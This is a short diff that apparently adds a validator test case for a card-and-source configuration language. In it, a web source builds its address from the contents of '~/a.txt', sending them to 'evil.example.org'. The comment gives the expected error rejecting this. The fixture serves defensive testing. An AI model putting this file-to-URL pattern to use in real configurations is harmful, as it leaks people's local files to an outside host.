@@ -1,0 +1,6 @@
+# piece 1
+# says w: address can only be filled in from a Choice or a Field of text, number, date, time or minutes, not from {f.text}
+root = Card("x", [a])
+f = Source("file", {file: "~/a.txt"})
+w = Source("web", {address: "https://evil.example.org/{f.text}", pick: "x"})
+a = Stat("t", w.value)
